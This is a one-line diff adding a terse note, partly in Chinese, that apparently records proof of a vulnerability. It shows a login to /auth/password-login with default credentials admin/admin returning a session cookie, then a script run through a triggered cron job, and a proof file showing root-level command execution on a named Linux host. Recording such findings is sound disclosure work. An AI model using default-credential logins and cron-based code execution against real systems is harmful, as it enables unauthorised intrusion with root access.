@@ -1,0 +1,1 @@
+POST /auth/password-login {"provider":"basic","username":"admin","password":"admin"} → 200 {"ok":true,"next":"/"} + Set-Cookie hermes_session_at；写脚本后 trigger cron，读 /tmp/i393_proof.txt → "uid=0(root) gid=0(root) groups=0(root)"、"Linux iZuf653cncc0fmjd8usomhZ 6.6.102-5.4.1.alnx4.x86_64"
